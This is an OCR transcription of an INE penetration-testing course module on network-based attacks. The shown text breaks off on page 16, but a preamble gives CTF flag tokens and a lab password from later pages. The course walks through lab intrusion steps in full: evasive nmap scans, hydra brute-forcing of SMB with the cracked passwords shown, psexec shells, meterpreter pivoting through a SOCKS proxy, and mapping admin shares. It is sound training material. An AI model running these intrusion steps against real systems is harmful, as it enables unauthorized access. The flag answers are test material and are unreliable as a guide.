@@ -1,0 +1,1592 @@
+SOURCE: /Users/aniketpandey/Desktop/ejpt/originals/module4.2.pdf
+TITLE: 4.2 Host & Network Penetration Testing: Network-Based Attacks
+PAGES: 35
+EMBEDDED SCREENSHOTS: 77 (pdfimages num 0-76)
+TEXT LAYER: only the repeated slide title and page numbers (2,434 characters); every piece of
+        content was read from the screenshots by OCR — grayscale full-frame psm3, right-hand panel
+        crop psm6, red-channel psm3 for coloured console text, 2x-upscale psm6 for small images,
+        an extra 2x psm6 pass over the CTF pages (30-35), and pixel-level checks where OCR was
+        garbled or the text sat on a highlight.
+FORMAT: one PAGE n section per PDF page, one [n] block per screenshot in page order. Where a page
+        is a collage of terminal panes, each visible pane is reproduced in reading order.
+
+OMITTED (not learning content): terminal window title bars and tab strips (`Shell No. 1`,
+`LXTerminal`, `File Actions Edit View Help`), desktop panels/taskbars/clock readouts, code-block
+`bash` bars with their copy icons (p32), the job-control line on p33 beginning
+`[1]+ Exit 127 https://...attackdefensecloudlabs.com/...`, shell tab-completion echoes, block
+cursors and the leftover `ff`/`f` of a half-typed command (reduced to the bare prompt), and all
+slide furniture: the repeated footer `4.2 Host & Network Penetration Testing: Network-Based
+Attacks`, the page numbers, and the INE watermark/logos (`xINE`, `JINE&`, `xINEG`). On page 30 the
+lab platform widget is omitted as well — `ACTIVITY STATUS`, `Lab Running`, `Stop lab` / `Open lab`,
+`Check Flag`, `TIME REMAINING`, `0 of 6 flags captured`, the `Your answer` boxes and the
+"Please keep this window open" notice — leaving the six CTF task descriptions.
+
+CORRECTIONS / RECONSTRUCTION (OCR was wrong or the capture is cut; each fix checked against the
+pixels):
+- p1  The fourth objectives heading prints as `Exploitation & Exploitation` on the slide (a course
+      typo for `Exploitation & Post-Exploitation`); kept verbatim. The right-hand column was split
+      by OCR between the full-frame and crop passes and is re-joined here.
+- p3  The OSI table is a graphic. Rows were read at 2x with per-layer crops: layer 1 protocols are
+      `USB, Ethernet Cables, Coax, Fiber, Hubs etc`, layer 5 protocols `APIs, NetBIOS, RPC`, and
+      layer 3's function reads `Responsible for logical addressing and routing.(Logical
+      Addressing)`. The small repeated `The OSI Model` heading inside the graphic is dropped.
+- p4  `445/tcp unfiltered microsoft-ds` on the -sA scan: the port column is illegible in the
+      capture and is restored from the command's `-p445,3389` argument plus the service names
+      visible on the two rows.
+- p4/p5/p9/p25 Captures that end mid-command are marked `[screenshot ends here]`; the scan results
+      that are not in the image are not invented.
+- p8  Port list restored to 49152 / 49153 / 49154 / 49155 / 49160 / 49161 (OCR produced `149153`
+      and similar).
+- p9  `/etc/hosts`: OCR dropped the `::1` on the first visible line; the top of the file is
+      scrolled off the window and is marked.
+- p9  `smb-protocols` dialects: the `NT LM 0.12 (SMBv1) [dangerous, but default]` line is drawn in
+      a very low-contrast style that OCR cannot read whole; the line is restored from its legible
+      fragments (`NT LM`, `dangerous, but default`) plus the tool's fixed output for a host
+      offering SMB1.
+- p10/p11/p15 nmap script keys normalised to `account_used`, `authentication_level`,
+      `challenge_response`, `message_signing` with `|_` terminators — the screenshots underline
+      these keys and OCR read the underscores as spaces.
+- p10 smbclient share names `ADMIN$`, `C$`, `IPC$`, `print$` (OCR: `ADMINS`, `cs`, `IPCs`,
+      `prints`); the `Anonymous login successful` line is kept.
+- p11 `password1` for OCR's `passwordl`; the hydra command is joined across its wrap at
+      `/usr/share/metasploit-framework/data/wordlists/unix_passwords.txt`.
+- p12 the `search socks` table's Description column is clipped by the window; reproduced as
+      visible, with the wrapped module paths joined.
+- p15 the guest / Null Session explanation is cut at `and soon.` — marked.
+- p16-p21 belong to a different lab run (10.0.19.243 / 10.0.28.125) from the demo.ine.local pages
+      (10.4.30.139 / 10.4.26.4). Both are transcribed exactly as shown and not reconciled.
+- p19/p20 `C:\Windows\system32>^C` for OCR's `>*C`, and `Terminate channel 7? [y/N] y`.
+- p14/p21 `dir D:`: the `.` and `..` `<DIR>` entries are restored (OCR dropped the dots).
+- p24 `ls -al` mode strings normalised to `-rw-r--r--` / `-rw-r-----`; the twelve `snmp-*.nse`
+      rows keep their sizes and dates.
+- p25 the start of the `snmp-*` scan output is scrolled off; the visible block begins at
+      `Status: up` and is marked. `System uptime: 8m52.49s (53249 timeticks)`.
+- p27 options table: `LHOST 192.168.0.3` is the module default, not the later `set LHOST` value,
+      and the Description column is clipped by the terminal — reproduced as far as visible. The
+      network diagram on the same page is rendered as a layout-preserving block; label positions
+      were read from word coordinates rather than assumed.
+- p28 the tiled pane clips the dnsspoof file line at `*.sportsfoo`; the `.com` suffix is restored
+      from p29, which prints the same command in full.
+- p31 `199/tcp open smux` (OCR read `= smux`). The ECDSA host-key fingerprint is pixel-verified
+      (`eb:f9:de:82:70:06:35:cc:d3:b5:6e:23:39:8c:60:f8`); the ED25519 fingerprint is not legible
+      at any scale and is marked rather than guessed.
+- p30 the six CTF task descriptions were read from the 2x pass; the surrounding lab widget is
+      excluded (see OMITTED).
+- p33/p34/p35 smbclient listings: `.`/`..` entries and the `blocks of size 1024` lines restored.
+      `type: command not found` is the real result of typing the Windows `type` command inside
+      smbclient.
+- p34 `cat /etc/hosts` reproduces the file's duplicate `target1.ine.local` entries exactly as
+      printed.
+- p34 the dropbox README's password line is typeset with a wide gap after `Sql!`; transcribed as
+      `Sql! Backup2024`. It is the db_admin password used on p35.
+- p34 the `Internal token:` line sits inside a text-selection highlight (dark-on-light), so it
+      resisted normal OCR. Read by thresholding the highlight: `Flag5_95e8d92b4d104ed497ff5a04f6c8b4f7`
+      — 32 hex characters, the same length as the other five tokens.
+- p35 `Flag6_df50207f0bf8425f8dbbcd03f5fd0c2a`: the terminal font draws `0` almost exactly like
+      `O`; the token is hex, so those glyphs are zeros.
+
+================================================================================
+PAGE 1
+================================================================================
+
+[1]
+4.2 Host & Network Penetration Testing: Network-Based Attacks
+
+Course Topic Overview
+
+• Host Discovery & Port Scanning
+• Service Enumeration
+• MITM & Network-Based Attacks
+• Windows Exploitation & Post-Exploitation
+• Linux Exploitation & Post-Exploitation
+
+[2]
+Learning Objectives:
+
+1. Host Discovery & Port Scanning
+• Demonstrate competency in identifying hosts on a target network through various host
+  discovery techniques applicable to both Windows and Linux.
+• Utilize network mapping and port scanning tools to identify open ports on target systems
+  and the services running on the open ports.
+
+2. Service Enumeration
+• Demonstrate competency in enumerating important information from services running on
+  both Windows and Linux systems.
+• Leverage enumeration tools and techniques like Nmap Scripts and other protocol specific
+  tools to enumerate information from specific network protocols (SMB, NetBIOS, SMTP,
+  FTP etc).
+
+3. MITM & Network-Based Attacks
+• Demonstrate competency in performing ARP Spoofing and DNS Spoofing attacks.
+• Demonstrate competency in performing ARP Poisoning and NBT-NS Poisoning attacks.
+• Leverage tools like arpspoof, dnsspoof and Responder to facilitate MITM Attacks.
+
+4. Exploitation & Exploitation
+• Demonstrate competency in exploiting Windows and Linux specific protocols and services
+  for initial access.
+• Demonstrate competency in performing advanced network-based Windows exploitation
+  techniques like SMB Relaying.
+• Demonstrate competency in performing post-exploitation activities on Windows and Linux
+  systems.
+
+================================================================================
+PAGE 2
+================================================================================
+
+[1]
+Network Protocols
+
+• In computer networks, hosts communicate with each other through the use of network
+  protocols.
+• Network protocols ensure that different computer systems, using different hardware and
+  software can communicate with each other.
+• There are a large number of network protocols used by different services for different
+  objectives/functionality.
+• Communication between different hosts via protocols is transferred/facilitated through
+  the use of packets.
+
+[2]
+Packets
+
+• The primary goal of networking is the exchange information between networked computers;
+  this information is transferred by packets.
+• Packets are nothing but streams of bits running as electric signals on physical media
+  used for data transmission. (Ethernet, Wi-Fi etc)
+• These electrical signals are then interpreted as bits (zeros and ones) that make up the
+  information.
+
+================================================================================
+PAGE 3
+================================================================================
+
+[1]
+The OSI Model
+
+• The OSI (Open Systems Interconnection) model is a conceptual framework that standardizes
+  the functions of a telecommunication or computing system into seven abstraction layers.
+• It was developed by the International Organization for Standardization (ISO) to
+  facilitate communication between different systems and devices, ensuring interoperability
+  and understanding across a wide range of networking technologies.
+• The OSI model is divided into seven layers, each representing a specific functionality in
+  the process of network communication.
+
+[2]
++---+-------------------+-------------------------------------------------------------+----------------------------+
+| 7 | APPLICATION LAYER | Provides network services directly to end-users or           | HTTP, FTP, IRC, SSH, DNS   |
+|   |                   | applications.                                                |                            |
++---+-------------------+-------------------------------------------------------------+----------------------------+
+| 6 | PRESENTATION      | Translates data between the application layer and lower      | SSL/TLS, JPEG, GIF, SSH,   |
+|   | LAYER             | layers. Responsible for data format translation, encryption, | IMAP                       |
+|   |                   | and compression to ensure that data is presented in a        |                            |
+|   |                   | readable format.                                             |                            |
++---+-------------------+-------------------------------------------------------------+----------------------------+
+| 5 | SESSION LAYER     | Manages sessions or connections between applications.        | APIs, NetBIOS, RPC         |
+|   |                   | Handles synchronization, dialog control, and token           |                            |
+|   |                   | management. (Interhost communication)                        |                            |
++---+-------------------+-------------------------------------------------------------+----------------------------+
+| 4 | TRANSPORT LAYER   | Ensures end-to-end communication and provides flow control.  | TCP, UDP                   |
++---+-------------------+-------------------------------------------------------------+----------------------------+
+| 3 | NETWORK LAYER     | Responsible for logical addressing and routing.(Logical      | IP, ICMP, IPSec            |
+|   |                   | Addressing)                                                  |                            |
++---+-------------------+-------------------------------------------------------------+----------------------------+
+| 2 | DATA LINK LAYER   | Manages access to the physical medium and provides error     | Ethernet, PPP, Switches    |
+|   |                   | detection. Responsible for framing, addressing, and error    | etc                        |
+|   |                   | checking of data frames. (Physical addressing)               |                            |
++---+-------------------+-------------------------------------------------------------+----------------------------+
+| 1 | PHYSICAL LAYER    | Deals with the physical connection between devices.          | USB, Ethernet Cables,      |
+|   |                   |                                                             | Coax, Fiber, Hubs etc      |
++---+-------------------+-------------------------------------------------------------+----------------------------+
+
+================================================================================
+PAGE 4
+================================================================================
+
+[1]
+root@attackdefense:~# nmap -sn 10.4.27.83
+Starting Nmap 7.91 ( https://nmap.org ) at 2023-11-29 00:32
+Nmap scan report for 10.4.27.83
+Host is up (0.0099s latency).
+Nmap done: 1 IP address (1 host up) scanned in 0.10 seconds
+root@attackdefense:~# nmap -Pn -sS -F 10.4.27.83
+Host discovery disabled (-Pn). All addresses will be marked 'up' and scan times will be slower.
+Starting Nmap 7.91 ( https://nmap.org ) at 2023-11-29 00:32 IST
+Nmap scan report for 10.4.27.83
+Host is up (0.0096s latency).
+Not shown: 92 closed ports
+PORT     STATE SERVICE
+135/tcp  open  msrpc
+139/tcp  open  netbios-ssn
+445/tcp  open  microsoft-ds
+3389/tcp open  ms-wbt-server
+49152/tcp open unknown
+49153/tcp open unknown
+49154/tcp open unknown
+49155/tcp open unknown
+
+Nmap done: 1 IP address (1 host up) scanned in 0.18 seconds
+
+[2]
+root@attackdefense:~# nmap -Pn -sA -p445,3389 10.4.27.83
+Host discovery disabled (-Pn). All addresses will be marked 'up' and scan times will be slower.
+Starting Nmap 7.91 ( https://nmap.org ) at 2023-11-29 00:33 IST
+Nmap scan report for 10.4.27.83
+Host is up (0.0093s latency).
+PORT     STATE      SERVICE
+445/tcp  unfiltered microsoft-ds
+3389/tcp unfiltered ms-wbt-server
+
+[3]
+root@attackdefense:~# nmap -Pn -sS -sV -F 10.4.27.83
+Host discovery disabled (-Pn). All addresses will be marked 'up' and scan times will be slower.
+Starting Nmap 7.91 ( https://nmap.org ) at 2023-11-29 00:37 IST
+[screenshot ends here — the scan results are not captured]
+
+[4]
+Wireshark packet list (fragment capture of the scans above; the frame-number and time
+columns are clipped at the left edge of the capture):
+
+IPv4  42   Fragmented IP protocol (proto=TCP 6, off=0, ID=8b50)  [Reassembled in...]
+IPv4  42   Fragmented IP protocol (proto=TCP 6, off=8, ID=8b50)  [Reassembled in...]
+TCP       4258170 → 445  [SYN] Seq=0 Win=1024 Len=0 MSS=1460
+IPv4  42   Fragmented IP protocol (proto=TCP 6, off=0, ID=c676)  [Reassembled in...]
+IPv4  42   Fragmented IP protocol (proto=TCP 6, off=8, ID=c676)  [Reassembled in...]
+TCP       4258170 → 80  [SYN] Seq=0 Win=1024 Len=0 MSS=1460
+IPv4  42   Fragmented IP protocol (proto=TCP 6, off=0, ID=1364)  [Reassembled in...]
+IPv4  42   Fragmented IP protocol (proto=TCP 6, off=8, ID=1364)  [Reassembled in...]
+
+================================================================================
+PAGE 5
+================================================================================
+
+[1]
+root@attackdefense:~# nmap -Pn -sS -sV -p80,445,3389 -f 10.4.27.83
+Host discovery disabled (-Pn). All addresses will be marked 'up' and scan times will be slower.
+Starting Nmap 7.91 ( https://nmap.org ) at 2023-11-29 00:39 IST
+Nmap scan report for 10.4.27.83
+Host is up (0.010s latency).
+PORT     STATE  SERVICE      VERSION
+80/tcp   closed http
+445/tcp  open   microsoft-ds Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+3389/tcp open   ssl/ms-wbt-server?
+Service Info: OS: Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+[2]
+Wireshark packet list and packet detail for the fragmented SYN to port 80:
+
+IPv4  42   Fragmented IP protocol (proto=TCP 6, off=0, ID=0b20)  [Reassembled in...]
+IPv4  42   Fragmented IP protocol (proto=TCP 6, off=8, ID=0b20)  [Reassembled in...]
+TCP       4250185 → 80  [SYN] Seq=0 Win=1024 Len=0 MSS=1460
+
+Protocol: TCP (6)
+Header checksum: 0x92d3 [validation disabled]
+[Header checksum status: Unverified]
+Source: 10.10.23.4
+Destination: 10.4.27.83
+[Reassembled IPv4 in frame: 20]
+Data (8 bytes)
+Data: c4090050145253b3
+[Length: 8]
+
+[3]
+root@attackdefense:~# nmap -Pn -sS -sV -p80,445,3389 -f --mtu 8 10.4.27.83
+Host discovery disabled (-Pn). All addresses will be marked 'up' and scan times will be slower.
+Starting Nmap 7.91 ( https://nmap.org ) at 2023-11-29 00:44 IST
+[screenshot ends here — the scan results are not captured]
+
+[4]
+root@attackdefense:~# nmap -Pn -sS -sV -p445,3389 -f --data-length 200 -D 10.10.23.1,10.10.23.2
+10.4.27.83
+Host discovery disabled (-Pn). All addresses will be marked 'up' and scan times will be slower.
+Starting Nmap 7.91 ( https://nmap.org ) at 2023-11-29 00:52 IST
+Nmap scan report for 10.4.27.83
+Host is up (0.011s latency).
+PORT     STATE SERVICE      VERSION
+445/tcp  open  microsoft-ds Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+3389/tcp open  ssl/ms-wbt-server?
+Service Info: OS: Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+[5]
+root@attackdefense:~# nmap -Pn -sS -sV -p445,3389 -f --data-length 200 -g 53 -D 10.10.23.1,10.1
+0.23.2 10.4.27.83
+Host discovery disabled (-Pn). All addresses will be marked 'up' and scan times will be slower.
+Starting Nmap 7.91 ( https://nmap.org ) at 2023-11-29 00:56 IST
+[screenshot ends here — the scan results are not captured]
+================================================================================
+PAGE 6
+================================================================================
+
+[1]
+SMB & NetBIOS Enumeration
+
+• NetBIOS and SMB are two different technologies, but they're related in the context of
+  networking and file sharing on Windows networks.
+• Let's break down each of them to understand their roles and how they differ:
+
+[2]
+NetBIOS (Network Basic Input/Output System)
+
+• NetBIOS is an API and a set of network protocols for providing communication services over
+  a local network. It's used primarily to allow applications on different computers to find
+  and interact with each other on a network.
+• Functions: NetBIOS offers three primary services:
+  + Name Service (NetBIOS-NS): Allows computers to register, unregister, and resolve names in
+    a local network.
+  + Datagram Service (NetBIOS-DGM): Supports connectionless communication and broadcasting
+  + Session Service (NetBIOS-SSN): Supports connection-oriented communication for more
+    reliable data transfers.
+• Ports: NetBIOS typically uses ports 137 (Name Service), 138 (Datagram Service), and 139
+  (Session Service) over UDP and TCP.
+
+================================================================================
+PAGE 7
+================================================================================
+
+[1]
+SMB (Server Message Block)
+
+• SMB is a network file sharing protocol that allows computers on a network to share files,
+  printers, and other resources. It is the primary protocol used in Windows networks for
+  these purposes.
+• Functions: SMB provides features for file and printer sharing, named pipes, and
+  inter-process communication (IPC). It allows users to access files on remote computers as
+  if they were local.
+• Versions: SMB has several versions:
+  + SMB 1.0: The original version, which had security vulnerabilities. It was used with older
+    operating systems like Windows XP.
+  + SMB 2.0/2.1: Introduced with Windows Vista/Windows Server 2008, offering improved
+    performance and security.
+  + SMB 3.0+: Introduced with Windows 8/Windows Server 2012, adding features like encryption,
+    multichannel support, and improvements for virtualization.
+• Ports: SMB generally uses port 445 for direct SMB traffic (bypassing NetBIOS) and port 139
+  when operating with NetBIOS.
+
+[2]
+SMB & NetBIOS Enumeration
+
+• While NetBIOS and SMB were once closely linked, modern networks rely primarily on SMB for
+  file and printer sharing, often using DNS and other mechanisms for name resolution instead
+  of NetBIOS.
+• Modern implementations of Windows primarily use SMB and can work without NetBIOS, however,
+  NetBIOS over TCP 139 is required for backward compatibility and are often enabled together.
+
+================================================================================
+PAGE 8
+================================================================================
+
+[1]
+root@INE:~# nmap demo.ine.local
+Starting Nmap 7.92 ( https://nmap.org ) at 2024-05-09 21:41 IST
+Nmap scan report for demo.ine.local (10.4.30.139)
+Host is up (0.0096s latency).
+Not shown: 990 closed tcp ports (reset)
+PORT      STATE SERVICE
+135/tcp   open  msrpc
+139/tcp   open  netbios-ssn
+445/tcp   open  microsoft-ds
+3389/tcp  open  ms-wbt-server
+49152/tcp open  unknown
+49153/tcp open  unknown
+49154/tcp open  unknown
+49155/tcp open  unknown
+49160/tcp open  unknown
+49161/tcp open  unknown
+
+[2]
+root@INE:~# nbtscan 10.10.4.0/24
+Doing NBT name scan for addresses from 10.10.4.0/24
+
+IP address       NetBIOS Name     Server    User             MAC address
+------------------------------------------------------------------------------
+10.10.4.0        Sendto failed: Permission denied
+10.10.4.255      Sendto failed: Permission denied
+root@INE:~# nbtscan 10.4.30.0/24
+Doing NBT name scan for addresses from 10.4.30.0/24
+
+IP address       NetBIOS Name     Server    User             MAC address
+------------------------------------------------------------------------------
+root@INE:~# nbtscan 10.4.30.0/20
+Doing NBT name scan for addresses from 10.4.30.0/20
+
+================================================================================
+PAGE 9
+================================================================================
+
+[1]
+[the top of /etc/hosts is scrolled off the window; the visible lines follow]
+
+::1             localhost ip6-localhost ip6-loopback
+fe00::0         ip6-localnet
+ff00::0         ip6-mcastprefix
+ff02::1         ip6-allnodes
+ff02::2         ip6-allrouters
+10.1.0.3        INE
+127.0.0.1       AttackDefense-Kali
+10.10.4.2       INE
+10.4.30.139     demo.ine.local
+10.4.26.4       demo1.ine.local
+root@INE:~# nmblookup -A 10.4.30.139
+Looking up status of 10.4.30.139
+No reply from 10.4.30.139
+root@INE:~# nmap -sU -p 137 10.4.30.139
+Starting Nmap 7.92 ( https://nmap.org ) at 2024-05-09 21:45 IST
+Nmap scan report for demo.ine.local (10.4.30.139)
+Host is up (0.0092s latency).
+PORT      STATE         SERVICE
+137/udp   open|filtered netbios-ns
+
+Nmap done: 1 IP address (1 host up) scanned in 0.45 seconds
+
+[2]
+root@INE:~# nmap -sU -sV -T4 --script nbstat.nse -p137 -Pn -n 10.4.30.139
+Starting Nmap 7.92 ( https://nmap.org ) at 2024-05-09 21:47 IST
+[screenshot ends here — the scan results are not captured]
+
+[3]
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 6.64 seconds
+root@INE:~# nmap -p445 --script smb-protocols demo.ine.local
+Starting Nmap 7.92 ( https://nmap.org ) at 2024-05-09 21:54 IST
+Stats: 0:00:04 elapsed; 0 hosts completed (1 up), 1 undergoing Script Scan
+NSE Timing: About 0.00% done
+Nmap scan report for demo.ine.local (10.4.30.139)
+Host is up (0.0091s latency).
+PORT    STATE SERVICE
+445/tcp open  microsoft-ds
+Host script results:
+| smb-protocols:
+|   dialects:
+|     NT LM 0.12 (SMBv1) [dangerous, but default]
+|     2.0.2
+|     2.1
+|     3.0
+|     3.0.2
+
+Nmap done: 1 IP address (1 host up) scanned in 5.55 seconds
+
+================================================================================
+PAGE 10
+================================================================================
+
+[1]
+root@INE:~# nmap -p445 --script smb-security-mode demo.ine.local
+Starting Nmap 7.92 ( https://nmap.org ) at 2024-05-09 21:55 IST
+Nmap scan report for demo.ine.local (10.4.30.139)
+Host is up (0.0091s latency).
+PORT    STATE SERVICE
+445/tcp open  microsoft-ds
+Host script results:
+| smb-security-mode:
+|   account_used: guest
+|   authentication_level: user
+|   challenge_response: supported
+|_  message_signing: disabled (dangerous, but default)
+
+Nmap done: 1 IP address (1 host up) scanned in 1.49 seconds
+
+[2]
+| smb-security-mode:
+|   account_used: guest
+|   challenge_response: supported
+|   authentication_level: user
+|_  message_signing: disabled (dangerous, but default)
+
+Nmap done: 1 IP address (1 host up) scanned in 1.49 seconds
+root@INE:~# smbclient -L demo.ine.local
+Enter WORKGROUP\root's password:
+
+	Sharename       Type      Comment
+	---------       ----      -------
+	ADMIN$          Disk      Remote Admin
+	C$              Disk      Default share
+	Documents       Disk
+	Downloads       Disk
+	IPC$            IPC       Remote IPC
+	print$          Disk      Printer Drivers
+	Public          Disk
+Reconnecting with SMB1 for workgroup listing.
+do_connect: Connection to demo.ine.local failed (Error NT_STATUS_RESOURCE_NAME_NOT_FOUND)
+Unable to connect with SMB1 -- no workgroup available
+root@INE:~#
+================================================================================
+PAGE 11
+================================================================================
+
+[1]
+root@INE:~# nmap -p445 --script smb-enum-users.nse 10.4.30.139
+Starting Nmap 7.92 ( https://nmap.org ) at 2024-05-09 21:59 IST
+Nmap scan report for demo.ine.local (10.4.30.139)
+Host is up (0.0092s latency).
+PORT    STATE SERVICE
+445/tcp open  microsoft-ds
+Host script results:
+| smb-enum-users:
+|   ATTACKDEFENSE\admin (RID: 1009)
+|     Flags: Normal user account, Password does not expire
+|   ATTACKDEFENSE\Administrator (RID: 500)
+|     Description: Built-in account for administering the computer/domain
+|     Flags: Normal user account, Password does not expire
+|   ATTACKDEFENSE\Guest (RID: 501)
+|     Description: Built-in account for guest access to the computer/domain
+|     Flags: Password not required, Normal user account, Account disabled, Password does
+|     not expire
+|_  ATTACKDEFENSE\root (RID: 1010)
+|     Flags: Normal user account, Password does not expire
+
+Nmap done: 1 IP address (1 host up) scanned in 2.78 seconds
+
+[2]
+Example: hydra -l user -P passlist.txt ftp://192.168.0.1
+root@INE:~# hydra -L users.txt -P /usr/share/metasploit-framework/data/wordlists/unix_password
+s.txt demo.ine.local smb
+Hydra v9.2 (c) 2021 by van Hauser/THC & David Maciejak - Please do not use in military or secr
+et service organizations, or for illegal purposes (this is non-binding, these *** ignore laws
+and ethics anyway).
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2024-05-09 22:01:54
+[INFO] Reduced number of tasks to 1 (smb does not like parallel connections)
+[DATA] max 1 task per 1 server, overall 1 task, 3027 login tries (1:3/p:1009), ~3027 tries per
+task
+[DATA] attacking smb://demo.ine.local:445/
+[445][smb] host: demo.ine.local login: admin password: tinkerbell
+[445][smb] host: demo.ine.local login: administrator password: password1
+[445][smb] host: demo.ine.local login: root password: elizabeth
+1 of 1 target successfully completed, 3 valid passwords found
+
+[3]
+root@INE:~# psexec.py administrator@demo.ine.local
+Impacket v0.9.25.dev1+20220131.200424.badf09d - Copyright 2021 SecureAuth Corporation
+Password:
+[*] Requesting shares on demo.ine.local.....
+[*] Found writable share ADMIN$
+[*] Uploading file tMGnDgwX.exe
+[*] Opening SVCManager on demo.ine.local.....
+[*] Creating service pCJa on demo.ine.local.....
+[*] Starting service pCJa.....
+[!] Press help for extra shell commands
+Microsoft Windows [Version 6.3.9600]
+(c) 2013 Microsoft Corporation. All rights reserved.
+
+================================================================================
+PAGE 12
+================================================================================
+
+[1]
+meterpreter > run autoroute -s 10.4.26.0/20
+[!] Meterpreter scripts are deprecated. Try post/multi/manage/autoroute.
+[!] Example: run post/multi/manage/autoroute OPTION=value [...]
+[*] Adding a route to 10.4.26.0/255.255.240.0...
+[+] Added route to 10.4.26.0/255.255.240.0 via 10.4.30.139
+Use the -p option to list all active routes
+
+[2]
+Matching Modules
+================
+
+   #  Name                                       Disclosure Date  Rank    Check  Description
+   -  ----                                       ---------------  ----    -----  -----------
+   0  auxiliary/server/socks_proxy                .                normal  No     SOCKS Proxy Server
+   1  auxiliary/server/socks_unc                  .                normal  No     SOCKS Proxy UNC Path Redirection
+   2  auxiliary/scanner/http/sockso_traversal     2012-03-14       normal  No     Sockso Music Host Server 1.5 Directory Traversal
+
+
+Interact with a module by name or index. For example info 2, use 2 or use auxiliary/scanner/h
+ttp/sockso_traversal
+
+msf6 exploit(windows/smb/psexec) > use 0
+
+[3]
+Name            Current Setting  Required  Description
+----            ---------------  --------  -----------
+PASSWORD                         no        Proxy password for SOCKS5 listener
+SRVHOST         0.0.0.0          yes       The address to listen on
+SRVPORT         1080             yes       The port to listen on
+USERNAME                         no        Proxy username for SOCKS5 listener
+VERSION         5                yes       The SOCKS version to use (Accepted: 4a, 5)
+
+Auxiliary action:
+
+   Name     Description
+   ----     -----------
+   Proxy    Run a SOCKS proxy server
+
+msf6 auxiliary(server/socks_proxy) > set VERSION 4a
+VERSION => 4a
+msf6 auxiliary(server/socks_proxy) > set SRVPORT 9050
+SRVPORT => 9050
+msf6 auxiliary(server/socks_proxy) > exploit
+
+================================================================================
+PAGE 13
+================================================================================
+
+[1]
+root@INE:~# proxychains nmap demo1.ine.local -sT -Pn -sV -p 445
+[proxychains] config file found: /etc/proxychains4.conf
+[proxychains] preloading /usr/lib/x86_64-linux-gnu/libproxychains.so.4
+[proxychains] DLL init: proxychains-ng 4.15
+Starting Nmap 7.92 ( https://nmap.org ) at 2024-05-09 22:09 IST
+[proxychains] Strict chain  ...  127.0.0.1:9050  ...  10.4.26.4:445  ...  OK
+[proxychains] Strict chain  ...  127.0.0.1:9050  ...  10.4.26.4:445  ...  OK
+Nmap scan report for demo1.ine.local (10.4.26.4)
+Host is up (0.072s latency).
+PORT    STATE SERVICE      VERSION
+445/tcp open  microsoft-ds Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+Service Info: OS: Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 6.64 seconds
+
+[2]
+meterpreter > migrate -N explorer.exe
+[*] Migrating from 1892 to 2704...
+[*] Migration completed successfully.
+meterpreter > shell
+Process 1388 created.
+Channel 1 created.
+Microsoft Windows [Version 6.3.9600]
+(c) 2013 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32>net view 10.4.26.4
+net view 10.4.26.4
+Shared resources at 10.4.26.4
+
+
+Share name  Type  Used as  Comment
+
+-------------------------------------------------------------------------------
+Documents   Disk
+K           Disk
+The command completed successfully.
+
+================================================================================
+PAGE 14
+================================================================================
+
+[1]
+C:\Windows\system32>net use D: \\10.4.26.4\Documents
+net use D: \\10.4.26.4\Documents
+The command completed successfully.
+
+C:\Windows\system32>net use K: \\10.4.26.4\K$
+net use K: \\10.4.26.4\K$
+The command completed successfully.
+
+[2]
+ Directory of D:\
+
+01/04/2022  05:22 AM    <DIR>          .
+01/04/2022  05:22 AM    <DIR>          ..
+01/04/2022  05:07 AM             1,425 Confidential.txt
+01/04/2022  05:22 AM                70 FLAG2.txt
+               2 File(s)          1,495 bytes
+               2 Dir(s)   6,604,689,408 bytes free
+
+================================================================================
+PAGE 15
+================================================================================
+
+[1]
+nmap -p445 --script smb-security-mode demo.ine.local
+nmap -p445 --script smb-security-mode demo.ine.local
+Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-01-27 13:37 IST
+Nmap scan report for demo.ine.local (10.0.19.243)
+Host is up (0.0030s latency).
+PORT    STATE SERVICE
+445/tcp open  microsoft-ds
+Host script results:
+| smb-security-mode:
+|   account_used: guest
+|   authentication_level: user
+|   challenge_response: supported
+|_  message_signing: disabled (dangerous, but default)
+
+Nmap done: 1 IP address (1 host up) scanned in 1.13 seconds
+
+We have tried to access the target SMB server using a guest user. We have received SMB security level
+information.
+
+We can find more information from the following link: [https://nmap.org/nsedoc/scripts/smb-security-
+mode.html]
+
+This clarifies that the nmap script uses the guest user for all the smb script scan. We can define
+another user also. But, we need valid credentials to access the target machine.
+
+The guest user is the default user available on all the windows operating systems.
+
+If an attacker has valid credentials on the target machine. Then, command execution is possible. It
+depends on the user privilege.
+
+Now, let's find that we have the Null Session ,i.e Anonymous access on the target machine using the
+smbclient tool.
+
+smbclient: smbclient is a client that can 'talk' to an SMB/CIFS server. It offers an interface similar to that
+of the ftp program. Operations include things like getting files from the server to the local machine,
+putting files from the local machine to the server, retrieving directory information from the server and
+soon.
+
+[screenshot ends here]
+================================================================================
+PAGE 16
+================================================================================
+
+[1]
+We can access the demo1.ine.local machine, i.e., 10.0.28.125.
+
+However, we cannot access that machine (10.0.28.125) from the Kali machine. So, here we need to
+perform pivoting by adding route from the Metasploit framework.
+
+Step 14: Let's add the route using the meterpreter session and identify the second machine service.
+
+Commands:
+CTRL + C
+y
+run autoroute -s 10.0.28.125/20
+
+C:\Windows\system32>^C
+Terminate channel 4? [y/N] y
+meterpreter > run autoroute -s 10.0.28.125/20
+[!] Meterpreter scripts are deprecated. Try post/multi/manage/autoroute.
+[!] Example: run post/multi/manage/autoroute OPTION=value [...]
+[*] Adding a route to 10.0.28.125/255.255.240.0...
+[+] Added route to 10.0.28.125/255.255.240.0 via 10.0.19.243
+Use the -p option to list all active routes
+meterpreter >
+
+We have successfully added the route to access the demo1.ine.local machine.
+
+Step 15: Now, let's start the socks proxy server to access the pivot system on the attacker's machine
+using the proxychains tool.
+
+First start the socks4a server using the Metasploit module.
+
+Socks4a Proxy Server: This module provides a socks4a proxy server with built-in Metasploit routing to
+relay connections. Source:: [https://www.rapid7.com/db/modules/auxiliary/server/socks4a/]
+
+Note: The proxychains should have configured with the following parameters (at the end of
